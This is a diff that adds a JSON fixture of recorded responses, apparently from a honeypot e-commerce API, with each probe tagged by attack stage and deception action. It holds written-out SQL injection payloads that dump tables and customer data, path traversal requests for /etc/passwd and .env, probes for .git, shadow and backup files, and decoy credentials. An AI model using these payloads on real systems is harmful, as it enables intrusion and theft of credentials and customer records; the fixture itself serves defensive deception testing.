@@ -1,0 +1,248 @@
+{
+  "mode": "source",
+  "responses": [
+    {
+      "name": "recon_robots",
+      "path": "/robots.txt",
+      "params": {},
+      "status": 404,
+      "content_type": "text/html; charset=utf-8",
+      "headers": {},
+      "stage": "UNKNOWN",
+      "action": "NORMAL",
+      "body": "<html>\r\n<head><title>404 Not Found</title></head>\r\n<body>\r\n<center><h1>404 Not Found</h1></center>\r\n<hr><center>nginx/1.24.0 (Ubuntu)</center>\r\n</body>\r\n</html>"
+    },
+    {
+      "name": "products",
+      "path": "/api/v1/products",
+      "params": {},
+      "status": 200,
+      "content_type": "application/json; charset=utf-8",
+      "headers": {},
+      "stage": "RECONNAISSANCE",
+      "action": "SLOW_RESPONSE",
+      "body": "{\"data\": [{\"id\": 1, \"name\": \"Dell PowerEdge R750 Server\", \"price\": 185000000.0, \"description\": \"2x Intel Xeon Gold 6330, 128GB ECC RAM, 4x 1.92TB Enterprise NVMe\", \"category\": \"Server\"}, {\"id\": 2, \"name\": \"Cisco Catalyst 9300L Switch\", \"price\": 72500000.0, \"description\": \"48 Ports PoE+, 4x 10G SFP+ Uplink, Network Essentials\", \"category\": \"Network\"}, {\"id\": 3, \"name\": \"ThinkPad P16 Gen 2 Workstation\", \"price\": 96000000.0, \"description\": \"Core i9-13980HX, 64GB DDR5, RTX 4000 Ada 12GB, 2TB SSD\", \"category\": \"Workstation\"}, {\"id\": 4, \"name\": \"Synology RackStation RS3621xs+\", \"price\": 112000000.0, \"description\": \"12-Bay Storage Server, Intel Xeon D-1541, 16GB ECC DDR4\", \"category\": \"Storage\"}], \"total\": 4}"
+    },
+    {
+      "name": "search",
+      "path": "/api/v1/products/search",
+      "params": {
+        "q": "Dell"
+      },
+      "status": 200,
+      "content_type": "application/json; charset=utf-8",
+      "headers": {},
+      "stage": "RECONNAISSANCE",
+      "action": "SLOW_RESPONSE",
+      "body": "{\"data\": [{\"id\": 1, \"name\": \"Dell PowerEdge R750 Server\", \"price\": 185000000.0, \"description\": \"2x Intel Xeon Gold 6330, 128GB ECC RAM, 4x 1.92TB Enterprise NVMe\", \"category\": \"Server\"}], \"total\": 1}"
+    },
+    {
+      "name": "bare_show",
+      "path": "/api/v1/products/search",
+      "params": {
+        "q": "SHOW TABLES"
+      },
+      "status": 200,
+      "content_type": "application/json; charset=utf-8",
+      "headers": {},
+      "stage": "RECONNAISSANCE",
+      "action": "SLOW_RESPONSE",
+      "body": "{\"data\": [], \"total\": 0}"
+    },
+    {
+      "name": "sql_version",
+      "path": "/api/v1/products/search",
+      "params": {
+        "q": "zz' UNION SELECT 1,@@version,database(),current_user(),NULL -- "
+      },
+      "status": 200,
+      "content_type": "application/json; charset=utf-8",
+      "headers": {},
+      "stage": "EXPLOITATION",
+      "action": "HONEYTOKEN_DECEPTION",
+      "body": "{\"data\": [{\"id\": 1, \"name\": \"10.11.7-MariaDB-2ubuntu2\", \"price\": \"nexstore_db\", \"description\": \"app_nexstore@localhost\", \"category\": null}], \"total\": 1}"
+    },
+    {
+      "name": "sql_tables",
+      "path": "/api/v1/products/search",
+      "params": {
+        "q": "zz' UNION SELECT 1,table_name,table_rows,NULL,NULL FROM information_schema.tables -- "
+      },
+      "status": 200,
+      "content_type": "application/json; charset=utf-8",
+      "headers": {},
+      "stage": "EXPLOITATION",
+      "action": "HONEYTOKEN_DECEPTION",
+      "body": "{\"data\": [{\"id\": 1, \"name\": \"products\", \"price\": 4, \"description\": null, \"category\": null}, {\"id\": 1, \"name\": \"categories\", \"price\": 4, \"description\": null, \"category\": null}, {\"id\": 1, \"name\": \"tbl_customers\", \"price\": 4, \"description\": null, \"category\": null}, {\"id\": 1, \"name\": \"tbl_customer_orders\", \"price\": 12, \"description\": null, \"category\": null}, {\"id\": 1, \"name\": \"tbl_admin_credentials\", \"price\": 1, \"description\": null, \"category\": null}, {\"id\": 1, \"name\": \"tbl_system_settings\", \"price\": 5, \"description\": null, \"category\": null}], \"total\": 6}"
+    },
+    {
+      "name": "sql_customers",
+      "path": "/api/v1/products/search",
+      "params": {
+        "q": "zz' UNION SELECT customer_id,company_name,contact_email,tax_id,contact_phone FROM tbl_customers -- "
+      },
+      "status": 200,
+      "content_type": "application/json; charset=utf-8",
+      "headers": {},
+      "stage": "POST_EXPLOITATION",
+      "action": "VULNERABLE_SERVICE",
+      "body": "{\"data\": [{\"id\": 1, \"name\": \"An Phat\", \"price\": \"purchasing@anphat.example.test\", \"description\": \"0100000001\", \"category\": \"0900000001\"}, {\"id\": 2, \"name\": \"Binh Minh\", \"price\": \"purchasing@binhminh.example.test\", \"description\": \"0100000002\", \"category\": \"0900000002\"}, {\"id\": 3, \"name\": \"Thanh Cong\", \"price\": \"purchasing@thanhcong.example.test\", \"description\": \"0100000003\", \"category\": \"0900000003\"}, {\"id\": 4, \"name\": \"Dong Nam\", \"price\": \"purchasing@dongnam.example.test\", \"description\": \"0100000004\", \"category\": \"0900000004\"}], \"total\": 4}"
+    },
+    {
+      "name": "bad_union",
+      "path": "/api/v1/products/search",
+      "params": {
+        "q": "zz' UNION SELECT 1,2 -- "
+      },
+      "status": 500,
+      "content_type": "application/json; charset=utf-8",
+      "headers": {},
+      "stage": "POST_EXPLOITATION",
+      "action": "VULNERABLE_SERVICE",
+      "body": "{\"error\": \"Internal server error\"}"
+    },
+    {
+      "name": "passwd",
+      "path": "/api/v1/documents/download",
+      "params": {
+        "file": "../../../../etc/passwd"
+      },
+      "status": 200,
+      "content_type": "text/plain; charset=utf-8",
+      "headers": {
+        "Cache-Control": "private, no-store"
+      },
+      "stage": "POST_EXPLOITATION",
+      "action": "VULNERABLE_SERVICE",
+      "body": "root:x:0:0:root:/root:/bin/bash\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nmysql:x:104:108:MySQL Server:/nonexistent:/bin/false\n"
+    },
+    {
+      "name": "env",
+      "path": "/api/v1/documents/download",
+      "params": {
+        "file": "../.env"
+      },
+      "status": 200,
+      "content_type": "text/plain; charset=utf-8",
+      "headers": {
+        "Cache-Control": "private, no-store"
+      },
+      "stage": "POST_EXPLOITATION",
+      "action": "VULNERABLE_SERVICE",
+      "body": "# Environment Configuration - NexStore Production\nAPP_NAME=NexStore\nAPP_ENV=production\nAPP_KEY=base64:h3T7uR4vJ9sL2qE6cW8mN1yP5aK0dF7bV3xZ9nG6rQ4=\nAPP_DEBUG=false\n\n# Database Credentials\nDB_CONNECTION=mysql\nDB_HOST=127.0.0.1\nDB_PORT=3306\nDB_DATABASE=nexstore_db\nDB_USERNAME=app_nexstore\nDB_PASSWORD=NexStoreSecretPass!2026\nBACKUP_FILE=/var/www/html/backups/nexstore_backup.sql\nCUSTOMER_EXPORT=/var/www/html/exports/customers.csv\n\n# Infrastructure Management\nFTP_HOST=127.0.0.1\nFTP_PORT=21\nFTP_USERNAME=administrator\nFTP_PASSWORD=Admin\n"
+    },
+    {
+      "name": "git",
+      "path": "/.git/config",
+      "params": {},
+      "status": 200,
+      "content_type": "text/plain; charset=utf-8",
+      "headers": {
+        "Cache-Control": "private, no-store"
+      },
+      "stage": "POST_EXPLOITATION",
+      "action": "VULNERABLE_SERVICE",
+      "body": "[core]\n  repositoryformatversion = 0\n  bare = false\n[remote \"origin\"]\n  url = https://git.nexstore.test/nexstore/app.git\n[deployment]\n  env = /var/www/html/.env\n  backup = /var/www/html/backups/nexstore_backup.sql\n  token = Admin\n"
+    },
+    {
+      "name": "csv",
+      "path": "/exports/customers.csv",
+      "params": {},
+      "status": 200,
+      "content_type": "text/csv; charset=utf-8",
+      "headers": {
+        "Cache-Control": "private, no-store",
+        "Content-Disposition": "attachment; filename=\"customers.csv\""
+      },
+      "stage": "POST_EXPLOITATION",
+      "action": "VULNERABLE_SERVICE",
+      "body": "customer_id,company_name,contact_email,tax_id,contact_phone,export_reference\r\n1,An Phat,purchasing@anphat.example.test,0100000001,0900000001,credential-000001\r\n2,Binh Minh,purchasing@binhminh.example.test,0100000002,0900000002,credential-000001\r\n3,Thanh Cong,purchasing@thanhcong.example.test,0100000003,0900000003,credential-000001\r\n4,Dong Nam,purchasing@dongnam.example.test,0100000004,0900000004,credential-000001\r\n"
+    },
+    {
+      "name": "backup",
+      "path": "/backup.sql",
+      "params": {},
+      "status": 200,
+      "content_type": "application/sql; charset=utf-8",
+      "headers": {
+        "Cache-Control": "private, no-store",
+        "Content-Disposition": "attachment; filename=\"nexstore_backup.sql\""
+      },
+      "stage": "POST_EXPLOITATION",
+      "action": "VULNERABLE_SERVICE",
+      "body": "-- export_reference: credential-000001\n-- Server version 10.11.7-MariaDB-2ubuntu2\n-- Database: nexstore_db\nBEGIN TRANSACTION;\nCREATE TABLE `products` (`id` INTEGER, `name` TEXT, `price` REAL, `description` TEXT, `category` TEXT);\nINSERT INTO `products` (`id`, `name`, `price`, `description`, `category`) VALUES (1, 'Dell PowerEdge R750 Server', 185000000.0, '2x Intel Xeon Gold 6330, 128GB ECC RAM, 4x 1.92TB Enterprise NVMe', 'Server');\nINSERT INTO `products` (`id`, `name`, `price`, `description`, `category`) VALUES (2, 'Cisco Catalyst 9300L Switch', 72500000.0, '48 Ports PoE+, 4x 10G SFP+ Uplink, Network Essentials', 'Network');\nINSERT INTO `products` (`id`, `name`, `price`, `description`, `category`) VALUES (3, 'ThinkPad P16 Gen 2 Workstation', 96000000.0, 'Core i9-13980HX, 64GB DDR5, RTX 4000 Ada 12GB, 2TB SSD', 'Workstation');\nINSERT INTO `products` (`id`, `name`, `price`, `description`, `category`) VALUES (4, 'Synology RackStation RS3621xs+', 112000000.0, '12-Bay Storage Server, Intel Xeon D-1541, 16GB ECC DDR4', 'Storage');\nCREATE TABLE `categories` (`id` INTEGER, `name` TEXT);\nINSERT INTO `categories` (`id`, `name`) VALUES (1, 'Server');\nINSERT INTO `categories` (`id`, `name`) VALUES (2, 'Network');\nINSERT INTO `categories` (`id`, `name`) VALUES (3, 'Workstation');\nINSERT INTO `categories` (`id`, `name`) VALUES (4, 'Storage');\nCREATE TABLE `tbl_customers` (`customer_id` INTEGER, `company_name` TEXT, `contact_email` TEXT, `tax_id` TEXT, `contact_phone` TEXT);\nINSERT INTO `tbl_customers` (`customer_id`, `company_name`, `contact_email`, `tax_id`, `contact_phone`) VALUES (1, 'An Phat', 'purchasing@anphat.example.test', '0100000001', '0900000001');\nINSERT INTO `tbl_customers` (`customer_id`, `company_name`, `contact_email`, `tax_id`, `contact_phone`) VALUES (2, 'Binh Minh', 'purchasing@binhminh.example.test', '0100000002', '0900000002');\nINSERT INTO `tbl_customers` (`customer_id`, `company_name`, `contact_email`, `tax_id`, `contact_phone`) VALUES (3, 'Thanh Cong', 'purchasing@thanhcong.example.test', '0100000003', '0900000003');\nINSERT INTO `tbl_customers` (`customer_id`, `company_name`, `contact_email`, `tax_id`, `contact_phone`) VALUES (4, 'Dong Nam', 'purchasing@dongnam.example.test', '0100000004', '0900000004');\nCREATE TABLE `tbl_customer_orders` (`order_id` INTEGER, `customer_id` INTEGER, `contact_email` TEXT, `tax_id` TEXT, `contract_value` REAL, `status` TEXT);\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1001, 1, 'purchasing@anphat.example.test', '0100000001', 185000000.0, 'completed');\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1002, 2, 'purchasing@binhminh.example.test', '0100000002', 72500000.0, 'completed');\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1003, 3, 'purchasing@thanhcong.example.test', '0100000003', 96000000.0, 'processing');\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1004, 4, 'purchasing@dongnam.example.test', '0100000004', 112000000.0, 'completed');\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1005, 1, 'purchasing@anphat.example.test', '0100000001', 370000000.0, 'processing');\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1006, 2, 'purchasing@binhminh.example.test', '0100000002', 145000000.0, 'completed');\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1007, 3, 'purchasing@thanhcong.example.test', '0100000003', 192000000.0, 'completed');\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1008, 4, 'purchasing@dongnam.example.test', '0100000004', 224000000.0, 'processing');\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1009, 1, 'purchasing@anphat.example.test', '0100000001', 555000000.0, 'completed');\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1010, 2, 'purchasing@binhminh.example.test', '0100000002', 217500000.0, 'processing');\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1011, 3, 'purchasing@thanhcong.example.test', '0100000003', 288000000.0, 'completed');\nINSERT INTO `tbl_customer_orders` (`order_id`, `customer_id`, `contact_email`, `tax_id`, `contract_value`, `status`) VALUES (1012, 4, 'purchasing@dongnam.example.test', '0100000004', 336000000.0, 'completed');\nCREATE TABLE `tbl_admin_credentials` (`id` INTEGER, `username` TEXT, `password` TEXT, `role` TEXT);\nINSERT INTO `tbl_admin_credentials` (`id`, `username`, `password`, `role`) VALUES (1, 'db_root', 'R00tP@ss#Secret', 'DatabaseOwner');\nCREATE TABLE `tbl_system_settings` (`id` INTEGER, `setting_key` TEXT, `setting_value` TEXT);\nINSERT INTO `tbl_system_settings` (`id`, `setting_key`, `setting_value`) VALUES (1, 'PAYMENT_SECRET', 'decoy-payment-secret-2026');\nINSERT INTO `tbl_system_settings` (`id`, `setting_key`, `setting_value`) VALUES (2, 'DB_PASSWORD', 'NexStoreSecretPass!2026');\nINSERT INTO `tbl_system_settings` (`id`, `setting_key`, `setting_value`) VALUES (3, 'DB_DATABASE', 'nexstore_db');\nINSERT INTO `tbl_system_settings` (`id`, `setting_key`, `setting_value`) VALUES (4, 'CUSTOMER_EXPORT', '/var/www/html/exports/customers.csv');\nINSERT INTO `tbl_system_settings` (`id`, `setting_key`, `setting_value`) VALUES (5, 'BACKUP_FILE', '/var/www/html/backups/nexstore_backup.sql');\nCOMMIT;\n"
+    },
+    {
+      "name": "shadow",
+      "path": "/etc/shadow",
+      "params": {},
+      "status": 403,
+      "content_type": "text/html; charset=utf-8",
+      "headers": {
+        "Cache-Control": "private, no-store"
+      },
+      "stage": "POST_EXPLOITATION",
+      "action": "VULNERABLE_SERVICE",
+      "body": "<html>\r\n<head><title>403 Forbidden</title></head>\r\n<body>\r\n<center><h1>403 Forbidden</h1></center>\r\n<hr><center>nginx/1.24.0 (Ubuntu)</center>\r\n</body>\r\n</html>\r\n"
+    },
+    {
+      "name": "missing",
+      "path": "/api/v1/documents/download",
+      "params": {
+        "file": "../missing.txt"
+      },
+      "status": 404,
+      "content_type": "text/html; charset=utf-8",
+      "headers": {
+        "Cache-Control": "private, no-store"
+      },
+      "stage": "POST_EXPLOITATION",
+      "action": "VULNERABLE_SERVICE",
+      "body": "<html>\r\n<head><title>404 Not Found</title></head>\r\n<body>\r\n<center><h1>404 Not Found</h1></center>\r\n<hr><center>nginx/1.24.0 (Ubuntu)</center>\r\n</body>\r\n</html>\r\n"
+    }
+  ],
+  "ftp": {
+    "USER administrator": "NO_MATCH",
+    "PASS Admin": "LOGIN_SUCCESS",
+    "PWD": "POST_LOGIN_ALLOWED",
+    "QUIT": "QUIT",
+    "different_ip": false
+  },
+  "forced_actions": [
+    {
+      "action": "NORMAL",
+      "status": 200,
+      "body": "{\"data\": [{\"id\": 1, \"name\": \"Dell PowerEdge R750 Server\", \"price\": 185000000.0, \"description\": \"2x Intel Xeon Gold 6330, 128GB ECC RAM, 4x 1.92TB Enterprise NVMe\", \"category\": \"Server\"}], \"total\": 1}"
+    },
+    {
+      "action": "SLOW_RESPONSE",
+      "status": 200,
+      "body": "{\"data\": [{\"id\": 1, \"name\": \"Dell PowerEdge R750 Server\", \"price\": 185000000.0, \"description\": \"2x Intel Xeon Gold 6330, 128GB ECC RAM, 4x 1.92TB Enterprise NVMe\", \"category\": \"Server\"}], \"total\": 1}"
+    },
+    {
+      "action": "MISLEADING_BANNER",
+      "status": 200,
+      "body": "{\"data\": [{\"id\": 1, \"name\": \"Dell PowerEdge R750 Server\", \"price\": 185000000.0, \"description\": \"2x Intel Xeon Gold 6330, 128GB ECC RAM, 4x 1.92TB Enterprise NVMe\", \"category\": \"Server\"}], \"total\": 1}"
+    },
+    {
+      "action": "VULNERABLE_SERVICE",
+      "status": 200,
+      "body": "{\"data\": [{\"id\": 1, \"name\": \"Dell PowerEdge R750 Server\", \"price\": 185000000.0, \"description\": \"2x Intel Xeon Gold 6330, 128GB ECC RAM, 4x 1.92TB Enterprise NVMe\", \"category\": \"Server\"}], \"total\": 1}"
+    },
+    {
+      "action": "HONEYTOKEN_DECEPTION",
+      "status": 200,
+      "body": "{\"data\": [{\"id\": 1, \"name\": \"Dell PowerEdge R750 Server\", \"price\": 185000000.0, \"description\": \"2x Intel Xeon Gold 6330, 128GB ECC RAM, 4x 1.92TB Enterprise NVMe\", \"category\": \"Server\"}], \"total\": 1}"
+    },
+    {
+      "action": "TEMPORARY_BANNER",
+      "status": null,
+      "body": "Action absent in this version"
+    },
+    {
+      "action": "GUIDED_RESPONSE",
+      "status": null,
+      "body": "Action absent in this version"
+    }
+  ]
+}
